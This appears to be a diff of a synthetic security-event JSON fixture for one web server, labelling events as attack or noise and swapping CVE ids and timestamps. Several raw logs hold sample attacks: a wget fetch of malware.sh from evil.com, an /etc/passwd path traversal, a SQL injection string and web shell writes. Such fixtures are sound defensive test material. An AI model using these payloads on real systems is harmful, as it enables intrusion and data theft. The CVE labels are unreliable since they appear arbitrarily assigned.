     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.26",
     "event_type": "process_spawn",
@@ -1077,11 +1077,11 @@
     "description": "Web server process spawned unexpected child process",
     "raw_log": "ppid=apache2 pid=31337 cmd=\"/bin/bash -c 'wget http://evil.com/malware.sh'\"",
     "is_noise": false,
-    "cve_id": "CVE-2025-64446"
+    "cve_id": "CVE-2016-3088"
   },
   {
-    "event_id": "14af42b7-0be6-42fe-baab-13223b0baf42",
-    "timestamp": "2026-11-05T16:12:36.670426+00:00",
+    "event_id": "796dbaf2-d1e2-48c8-a176-d8265bd101fe",
+    "timestamp": "2026-11-30T05:45:40.531789+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.215",
     "event_type": "web_exploit_attempt",
@@ -1089,11 +1089,11 @@
     "description": "HTTP request with exploit payload targeting public-facing application",
     "raw_log": "src=203.0.113.99 dst=203.0.113.10 method=POST uri=\"/cgi-bin/admin.cgi\" payload=\"../../../../etc/passwd\" status=200 user_agent=\"curl/7.88\"",
     "is_noise": false,
-    "cve_id": "CVE-2025-64446"
+    "cve_id": "CVE-2016-3088"
   },
   {
-    "event_id": "9da9ec55-9b12-4304-88b9-6c0c8c8e7e44",
-    "timestamp": "2026-11-08T15:45:36.670426+00:00",
+    "event_id": "60d80080-61e6-41ac-8cc0-bebf13f4f14d",
+    "timestamp": "2026-12-03T05:18:40.531789+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.119",
     "event_type": "web_exploit_attempt",
@@ -1101,11 +1101,11 @@
     "description": "HTTP request with exploit payload targeting public-facing application",
     "raw_log": "src=203.0.113.99 dst=203.0.113.10 method=POST uri=\"/cgi-bin/admin.cgi\" payload=\"../../../../etc/passwd\" status=200 user_agent=\"curl/7.88\"",
     "is_noise": false,
-    "cve_id": "CVE-2025-64446"
+    "cve_id": "CVE-2016-3088"
   },
   {
-    "event_id": "820badc6-eec9-442c-83db-84189426882a",
-    "timestamp": "2026-11-08T23:36:36.670426+00:00",
+    "event_id": "e11b60be-69f3-43bb-8880-5e182205b405",
+    "timestamp": "2026-12-03T13:09:40.531789+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.224",
     "event_type": "web_exploit_attempt",
@@ -1113,11 +1113,11 @@
     "description": "SQL injection attempt detected on login endpoint",
     "raw_log": "src=198.51.100.44 dst=203.0.113.10 method=POST uri=\"/api/login\" payload=\"' OR 1=1--\" status=500",
     "is_noise": false,
-    "cve_id": "CVE-2025-64446"
+    "cve_id": "CVE-2016-3088"
   },
   {
-    "event_id": "99785f77-828a-41ec-b459-044c0d995a14",
-    "timestamp": "2026-11-09T03:16:36.670426+00:00",
+    "event_id": "197ed20e-e116-4441-a145-8d93932ea857",
+    "timestamp": "2026-12-03T16:49:40.531789+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "10.85.208.125",
     "event_type": "scheduled_task",
@@ -1125,11 +1125,11 @@
     "description": "Routine scheduled maintenance task executed",
     "raw_log": "task=DiskCleanup user=SYSTEM trigger=daily result=SUCCESS",
     "is_noise": true,
-    "cve_id": "CVE-2025-64446"
+    "cve_id": "CVE-2016-3088"
   },
   {
-    "event_id": "a7cea0c6-c56c-4225-a80e-3e23da8f2cd3",
-    "timestamp": "2026-11-10T23:13:36.670426+00:00",
+    "event_id": "ed1cdef4-cfae-4db8-9ffa-28dbf92100a9",
+    "timestamp": "2026-12-05T12:46:40.531789+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.114",
     "event_type": "waf_alert",
@@ -1137,11 +1137,11 @@
     "description": "WAF blocked request matching CVE signature",
     "raw_log": "src=185.220.101.3 dst=203.0.113.10 rule_id=990001 action=BLOCK msg=\"Remote Command Execution attempt\"",
     "is_noise": false,
-    "cve_id": "CVE-2025-64446"
+    "cve_id": "CVE-2016-3088"
   },
   {
-    "event_id": "abbb3f1a-50ac-4895-8275-feab4f3ec60c",
-    "timestamp": "2026-11-11T06:00:36.670426+00:00",
+    "event_id": "6fa6d5db-0deb-474a-8d35-b470135c6449",
+    "timestamp": "2026-12-05T19:33:40.531789+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.167",
     "event_type": "file_write",
@@ -1149,11 +1149,11 @@
     "description": "Web shell written to public web root",
     "raw_log": "path=/var/www/html/shell.php size=2048 user=www-data action=CREATE",
     "is_noise": false,
-    "cve_id": "CVE-2025-64446"
+    "cve_id": "CVE-2016-3088"
   },
   {
-    "event_id": "090574bf-d130-44f5-8c17-2be588e6f346",
-    "timestamp": "2026-11-06T08:22:36.693415+00:00",
+    "event_id": "7af480cb-32de-414d-acee-c5943989d9d2",
+    "timestamp": "2026-11-30T21:55:40.534795+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.55",
     "event_type": "web_exploit_attempt",
@@ -1161,11 +1161,11 @@
     "description": "HTTP request with exploit payload targeting public-facing application",
     "raw_log": "src=203.0.113.99 dst=203.0.113.10 method=POST uri=\"/cgi-bin/admin.cgi\" payload=\"../../../../etc/passwd\" status=200 user_agent=\"curl/7.88\"",
     "is_noise": false,
-    "cve_id": "CVE-2022-40684"
+    "cve_id": "CVE-2016-4437"
   },
   {
-    "event_id": "5655dd23-155d-43e9-8de7-7c48b2ea9c29",
-    "timestamp": "2026-11-06T15:34:36.693415+00:00",
+    "event_id": "4a0a8bbe-9372-4399-b7b4-2cb137858d41",
+    "timestamp": "2026-12-01T05:07:40.534795+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.74",
     "event_type": "web_exploit_attempt",
@@ -1173,11 +1173,11 @@
     "description": "HTTP request with exploit payload targeting public-facing application",
     "raw_log": "src=203.0.113.99 dst=203.0.113.10 method=POST uri=\"/cgi-bin/admin.cgi\" payload=\"../../../../etc/passwd\" status=200 user_agent=\"curl/7.88\"",
     "is_noise": false,
-    "cve_id": "CVE-2022-40684"
+    "cve_id": "CVE-2016-4437"
   },
   {
-    "event_id": "0c020ff7-98ef-4d4a-a260-a9fef731aa80",
-    "timestamp": "2026-11-07T06:18:36.693415+00:00",
+    "event_id": "09ade7b9-c35c-4ea6-8b2d-724a21961b4d",
+    "timestamp": "2026-12-01T19:51:40.534795+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.232",
     "event_type": "web_exploit_attempt",
@@ -1185,11 +1185,11 @@
     "description": "SQL injection attempt detected on login endpoint",
     "raw_log": "src=198.51.100.44 dst=203.0.113.10 method=POST uri=\"/api/login\" payload=\"' OR 1=1--\" status=500",
     "is_noise": false,
-    "cve_id": "CVE-2022-40684"
+    "cve_id": "CVE-2016-4437"
   },
   {
-    "event_id": "e329cefc-60d0-4a9f-94fd-3e607714a5dd",
-    "timestamp": "2026-11-07T09:12:36.693415+00:00",
+    "event_id": "3eb36e5d-7472-48d6-9ea4-c5976f313950",
+    "timestamp": "2026-12-01T22:45:40.534795+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.68",
     "event_type": "file_write",
@@ -1197,11 +1197,11 @@
     "description": "Web shell written to public web root",
     "raw_log": "path=/var/www/html/shell.php size=2048 user=www-data action=CREATE",
     "is_noise": false,
-    "cve_id": "CVE-2022-40684"
+    "cve_id": "CVE-2016-4437"
   },
   {
-    "event_id": "37c9a30b-2e8b-46d4-a6a0-8691545636e0",
-    "timestamp": "2026-11-07T12:19:36.693415+00:00",
+    "event_id": "bea30a91-8a1e-46f1-ba27-094bededc555",
+    "timestamp": "2026-12-02T01:52:40.534795+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.1",
     "event_type": "process_spawn",
@@ -1209,11 +1209,11 @@
     "description": "Web server process spawned unexpected child process",
     "raw_log": "ppid=apache2 pid=31337 cmd=\"/bin/bash -c 'wget http://evil.com/malware.sh'\"",
     "is_noise": false,
-    "cve_id": "CVE-2022-40684"
+    "cve_id": "CVE-2016-4437"
   },
   {
-    "event_id": "89214936-481d-45db-a4bb-ea23d7fd5a4c",
-    "timestamp": "2026-11-10T01:32:36.693415+00:00",
+    "event_id": "66addc04-49b0-41bf-af88-4ee34101c248",
+    "timestamp": "2026-12-04T15:05:40.534795+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "10.97.151.56",
     "event_type": "antivirus_scan",
@@ -1221,11 +1221,11 @@
     "description": "Scheduled antivirus scan completed",
     "raw_log": "engine=ClamAV files_scanned=42000 threats_found=0 duration_s=300",
     "is_noise": true,
-    "cve_id": "CVE-2022-40684"
+    "cve_id": "CVE-2016-4437"
   },
   {
-    "event_id": "fb1cf0b3-a361-41de-a27a-b1b0ae34e821",
-    "timestamp": "2026-11-11T03:48:36.693415+00:00",
+    "event_id": "614ad32b-089f-4abf-b1f6-97f930141d5d",
+    "timestamp": "2026-12-05T17:21:40.534795+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.43",
     "event_type": "waf_alert",
@@ -1233,11 +1233,11 @@
     "description": "WAF blocked request matching CVE signature",
     "raw_log": "src=185.220.101.3 dst=203.0.113.10 rule_id=990001 action=BLOCK msg=\"Remote Command Execution attempt\"",
     "is_noise": false,
-    "cve_id": "CVE-2022-40684"
+    "cve_id": "CVE-2016-4437"
   },
   {
-    "event_id": "a0af22e0-ccd1-4cb7-93dd-6cd3fc23a011",
-    "timestamp": "2026-11-11T03:50:36.693415+00:00",
+    "event_id": "27f4afac-5e81-431a-ba16-6fa578bcefb7",
+    "timestamp": "2026-12-05T17:23:40.534795+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "10.31.160.15",
     "event_type": "dns_query",
@@ -1245,11 +1245,11 @@
     "description": "Routine DNS query to known CDN",
     "raw_log": "query=cdn.jsdelivr.net qtype=A response=104.21.0.0 ttl=300",
     "is_noise": true,
-    "cve_id": "CVE-2022-40684"
+    "cve_id": "CVE-2016-4437"
   },
   {
-    "event_id": "77c59af0-ecd2-4ba7-935d-40ce44bd842f",
-    "timestamp": "2026-11-05T18:47:36.694413+00:00",
+    "event_id": "86048ba8-b83a-44ad-b9e0-49d9746576f5",
+    "timestamp": "2026-11-30T08:20:40.599506+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.41",
     "event_type": "waf_alert",
@@ -1257,11 +1257,11 @@
     "description": "WAF blocked request matching CVE signature",
     "raw_log": "src=185.220.101.3 dst=203.0.113.10 rule_id=990001 action=BLOCK msg=\"Remote Command Execution attempt\"",
     "is_noise": false,
-    "cve_id": "CVE-2017-5638"
+    "cve_id": "CVE-2025-64446"
   },
   {
-    "event_id": "4a7fe609-a55a-495f-be3e-e962d55bf787",
-    "timestamp": "2026-11-06T01:08:36.694413+00:00",
+    "event_id": "f9a1b6f5-a990-4fcd-927c-059fc808c996",
+    "timestamp": "2026-11-30T14:41:40.599506+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.21",
     "event_type": "file_write",
@@ -1269,11 +1269,11 @@
     "description": "Web shell written to public web root",
     "raw_log": "path=/var/www/html/shell.php size=2048 user=www-data action=CREATE",
     "is_noise": false,
-    "cve_id": "CVE-2017-5638"
+    "cve_id": "CVE-2025-64446"
   },
   {
-    "event_id": "7a331bb9-8e4b-4388-a6c7-faa3998b70fa",
-    "timestamp": "2026-11-06T09:37:36.694413+00:00",
+    "event_id": "b5e50b78-1903-496a-9033-a47777857e03",
+    "timestamp": "2026-11-30T23:10:40.599506+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.129",
     "event_type": "web_exploit_attempt",
@@ -1281,11 +1281,11 @@
     "description": "SQL injection attempt detected on login endpoint",
     "raw_log": "src=198.51.100.44 dst=203.0.113.10 method=POST uri=\"/api/login\" payload=\"' OR 1=1--\" status=500",
     "is_noise": false,
-    "cve_id": "CVE-2017-5638"
+    "cve_id": "CVE-2025-64446"
   },
   {
-    "event_id": "337b0e15-5574-4cfd-be10-32eabaf309f7",
-    "timestamp": "2026-11-08T20:36:36.694413+00:00",
+    "event_id": "a4515e6c-a26c-4a5b-996e-1e0dc0c7dcca",
+    "timestamp": "2026-12-03T10:09:40.599506+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "10.104.160.62",
     "event_type": "dns_query",
@@ -1293,11 +1293,11 @@
     "description": "Routine DNS query to known CDN",
     "raw_log": "query=cdn.jsdelivr.net qtype=A response=104.21.0.0 ttl=300",
     "is_noise": true,
-    "cve_id": "CVE-2017-5638"
+    "cve_id": "CVE-2025-64446"
   },
   {
-    "event_id": "2e002d4d-14e9-4e97-b886-97b59c355bb8",
-    "timestamp": "2026-11-09T17:04:36.694413+00:00",
+    "event_id": "88914d86-cdb1-43ee-857a-c524d302252a",
+    "timestamp": "2026-12-04T06:37:40.599506+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.18",
     "event_type": "web_exploit_attempt",
@@ -1305,11 +1305,11 @@
     "description": "HTTP request with exploit payload targeting public-facing application",
     "raw_log": "src=203.0.113.99 dst=203.0.113.10 method=POST uri=\"/cgi-bin/admin.cgi\" payload=\"../../../../etc/passwd\" status=200 user_agent=\"curl/7.88\"",
     "is_noise": false,
-    "cve_id": "CVE-2017-5638"
+    "cve_id": "CVE-2025-64446"
   },
   {
-    "event_id": "c8fe7d07-d8a0-48b1-859a-f2f180416a11",
-    "timestamp": "2026-11-10T11:04:36.694413+00:00",
+    "event_id": "e52f8d76-b9b0-4083-aefe-9ef0af67e3b2",
+    "timestamp": "2026-12-05T00:37:40.599506+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "10.126.20.159",
     "event_type": "scheduled_task",
@@ -1317,11 +1317,11 @@
     "description": "Routine scheduled maintenance task executed",
     "raw_log": "task=DiskCleanup user=SYSTEM trigger=daily result=SUCCESS",
     "is_noise": true,
-    "cve_id": "CVE-2017-5638"
+    "cve_id": "CVE-2025-64446"
   },
   {
-    "event_id": "4edec669-dab8-4eff-bff6-c18d48cba2b4",
-    "timestamp": "2026-11-10T21:25:36.694413+00:00",
+    "event_id": "5e9bb08e-4f92-4c60-95ce-d711bbb626b8",
+    "timestamp": "2026-12-05T10:58:40.599506+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "10.214.161.240",
     "event_type": "software_update",
@@ -1329,11 +1329,11 @@
     "description": "Software update check initiated",
     "raw_log": "process=updater.exe url=https://update.vendor.com status=304",
     "is_noise": true,
-    "cve_id": "CVE-2017-5638"
+    "cve_id": "CVE-2025-64446"
   },
   {
-    "event_id": "94b58b69-4640-4d1d-a22f-65f3ebbd300e",
-    "timestamp": "2026-11-11T04:17:36.694413+00:00",
+    "event_id": "6410aa05-81df-4004-8fce-e88ebf1cd49f",
+    "timestamp": "2026-12-05T17:50:40.599506+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.246",
     "event_type": "process_spawn",
@@ -1341,11 +1341,11 @@
     "description": "Web server process spawned unexpected child process",
     "raw_log": "ppid=apache2 pid=31337 cmd=\"/bin/bash -c 'wget http://evil.com/malware.sh'\"",
     "is_noise": false,
-    "cve_id": "CVE-2017-5638"
+    "cve_id": "CVE-2025-64446"
   },
   {
-    "event_id": "6be3ffc3-0019-473d-aad1-e60a0019d216",
-    "timestamp": "2026-11-11T06:07:36.694413+00:00",
+    "event_id": "afca0a6d-14ac-4cf9-8933-2469bf4d83d8",
+    "timestamp": "2026-12-05T19:40:40.599506+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.150",
     "event_type": "web_exploit_attempt",
@@ -1353,11 +1353,11 @@
     "description": "HTTP request with exploit payload targeting public-facing application",
     "raw_log": "src=203.0.113.99 dst=203.0.113.10 method=POST uri=\"/cgi-bin/admin.cgi\" payload=\"../../../../etc/passwd\" status=200 user_agent=\"curl/7.88\"",
     "is_noise": false,
-    "cve_id": "CVE-2017-5638"
+    "cve_id": "CVE-2025-64446"
   },
   {
-    "event_id": "27575796-6112-404b-993c-c289502a1b33",
-    "timestamp": "2026-11-06T14:40:36.695414+00:00",
+    "event_id": "40074f6c-aa4b-4c68-86a4-7811ed3db4e9",
+    "timestamp": "2026-12-01T04:13:40.601877+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.160",
     "event_type": "web_exploit_attempt",
@@ -1365,11 +1365,11 @@
     "description": "HTTP request with exploit payload targeting public-facing application",
     "raw_log": "src=203.0.113.99 dst=203.0.113.10 method=POST uri=\"/cgi-bin/admin.cgi\" payload=\"../../../../etc/passwd\" status=200 user_agent=\"curl/7.88\"",
     "is_noise": false,
-    "cve_id": "CVE-2025-24813"
+    "cve_id": "CVE-2024-38856"
   },
   {
-    "event_id": "be78d03c-748c-4ef2-97ab-545e4c0421f2",
-    "timestamp": "2026-11-07T20:30:36.695414+00:00",
+    "event_id": "e6ba32fc-11e4-45c7-ac2e-8f6d94b4808e",
+    "timestamp": "2026-12-02T10:03:40.601877+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "10.35.125.95",
     "event_type": "antivirus_scan",
@@ -1377,11 +1377,11 @@
     "description": "Scheduled antivirus scan completed",
     "raw_log": "engine=ClamAV files_scanned=42000 threats_found=0 duration_s=300",
     "is_noise": true,
-    "cve_id": "CVE-2025-24813"
+    "cve_id": "CVE-2024-38856"
   },
   {
-    "event_id": "b46b667f-ce11-49ae-8196-d9e647871908",
-    "timestamp": "2026-11-08T05:28:36.695414+00:00",
+    "event_id": "d67f5a7a-d27c-4353-96b3-fcd419935410",
+    "timestamp": "2026-12-02T19:01:40.601877+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.238",
     "event_type": "process_spawn",
@@ -1389,11 +1389,11 @@
     "description": "Web server process spawned unexpected child process",
     "raw_log": "ppid=apache2 pid=31337 cmd=\"/bin/bash -c 'wget http://evil.com/malware.sh'\"",
     "is_noise": false,
-    "cve_id": "CVE-2025-24813"
+    "cve_id": "CVE-2024-38856"
   },
   {
-    "event_id": "cc05b3c2-0f82-4407-824a-f0c28e742d6f",
-    "timestamp": "2026-11-08T09:53:36.695414+00:00",
+    "event_id": "b16a9347-8939-4962-b1c0-c0da9e0ef520",
+    "timestamp": "2026-12-02T23:26:40.601877+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.118",
     "event_type": "waf_alert",
@@ -1401,11 +1401,11 @@
     "description": "WAF blocked request matching CVE signature",
     "raw_log": "src=185.220.101.3 dst=203.0.113.10 rule_id=990001 action=BLOCK msg=\"Remote Command Execution attempt\"",
     "is_noise": false,
-    "cve_id": "CVE-2025-24813"
+    "cve_id": "CVE-2024-38856"
   },
   {
-    "event_id": "565273d9-172d-4760-83ce-d7980cedad66",
-    "timestamp": "2026-11-08T13:59:36.695414+00:00",
+    "event_id": "5a7de50b-a9ad-4eb0-8d84-d193867c6f3b",
+    "timestamp": "2026-12-03T03:32:40.601877+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "10.80.224.214",
     "event_type": "user_logon",
@@ -1413,11 +1413,11 @@
     "description": "Normal business-hours workstation logon",
     "raw_log": "user=jsmith src=10.20.5.10 logon_type=Interactive hour=09 day=Monday",
     "is_noise": true,
-    "cve_id": "CVE-2025-24813"
+    "cve_id": "CVE-2024-38856"
   },
   {
-    "event_id": "d69fb566-cad2-4258-9218-cd354da1889f",
-    "timestamp": "2026-11-08T19:17:36.695414+00:00",
+    "event_id": "31a5f687-a853-4443-adbd-b24c2d10ab88",
+    "timestamp": "2026-12-03T08:50:40.601877+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.102",
     "event_type": "web_exploit_attempt",
@@ -1425,11 +1425,11 @@
     "description": "HTTP request with exploit payload targeting public-facing application",
     "raw_log": "src=203.0.113.99 dst=203.0.113.10 method=POST uri=\"/cgi-bin/admin.cgi\" payload=\"../../../../etc/passwd\" status=200 user_agent=\"curl/7.88\"",
     "is_noise": false,
-    "cve_id": "CVE-2025-24813"
+    "cve_id": "CVE-2024-38856"
   },
   {
-    "event_id": "7100219a-6a0b-45bb-bdad-5942b7d1e772",
-    "timestamp": "2026-11-09T09:36:36.695414+00:00",
+    "event_id": "a9725fca-2592-4d81-bcc7-fb538e4f120e",
+    "timestamp": "2026-12-03T23:09:40.601877+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "10.135.67.239",
     "event_type": "scheduled_task",
@@ -1437,11 +1437,11 @@
     "description": "Routine scheduled maintenance task executed",
     "raw_log": "task=DiskCleanup user=SYSTEM trigger=daily result=SUCCESS",
     "is_noise": true,
-    "cve_id": "CVE-2025-24813"
+    "cve_id": "CVE-2024-38856"
   },
   {
-    "event_id": "95db59b9-7b4e-465b-b497-f967f6a4235c",
-    "timestamp": "2026-11-10T08:04:36.695414+00:00",
+    "event_id": "a8391143-1ac7-4fbb-8d8a-5845a445c6fe",
+    "timestamp": "2026-12-04T21:37:40.601877+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.172",
     "event_type": "web_exploit_attempt",
@@ -1449,11 +1449,11 @@
     "description": "SQL injection attempt detected on login endpoint",
     "raw_log": "src=198.51.100.44 dst=203.0.113.10 method=POST uri=\"/api/login\" payload=\"' OR 1=1--\" status=500",
     "is_noise": false,
-    "cve_id": "CVE-2025-24813"
+    "cve_id": "CVE-2024-38856"
   },
   {
-    "event_id": "80716f6e-fb41-4159-8fec-4792a0f0a694",
-    "timestamp": "2026-11-11T00:00:36.695414+00:00",
+    "event_id": "42b79c0f-3ca3-4049-843b-6263f543ec64",
+    "timestamp": "2026-12-05T13:33:40.601877+00:00",
     "asset_id": "SRV-WEB-001",
     "source_ip": "203.0.113.3",
     "event_type": "file_write",
@@ -1461,6 +1461,6 @@
     "description": "Web shell written to public web root",
     "raw_log": "path=/var/www/html/shell.php size=2048 user=www-data action=CREATE",
     "is_noise": false,
-    "cve_id": "CVE-2025-24813"
+    "cve_id": "CVE-2024-38856"
   }
 ]
